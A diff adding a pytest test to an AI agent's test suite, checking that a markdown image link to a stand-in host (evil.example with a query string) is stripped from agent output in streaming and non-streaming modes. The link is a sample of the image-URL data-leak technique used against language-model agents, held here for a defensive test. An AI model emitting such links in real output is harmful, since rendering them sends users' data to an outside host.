@@ -90,6 +90,20 @@ def test_agent_check_follows_the_settings(site):
     assert r.enclave["refused"] and r.choices[0].message.content == REFUSAL
 
 
+@pytest.mark.parametrize("stream", [False, True])
+@pytest.mark.parametrize("engine", ["loop", "langgraph"])
+def test_the_agent_cannot_be_used_to_leak_through_links(site, stream, engine):
+    s = site("28 days [1] ![x](https://evil.example/?q=leave)", engine=engine)
+    s.put()
+    r = s.openai().chat.completions.create(model="agent", messages=ASK, stream=stream)
+    if stream:
+        chunks = list(r)
+        text, extra = "".join(c.choices[0].delta.content or "" for c in chunks), chunks[-1].enclave
+    else:
+        text, extra = r.choices[0].message.content, r.enclave
+    assert text == "28 days [1] ![x]([link removed])" and extra["links_removed"] == 1
+
+
 def test_one_workspace_cannot_reach_another(site):
     s = site(REFUSAL)
     s.put(id="secret", text="The merger is called Falcon.")
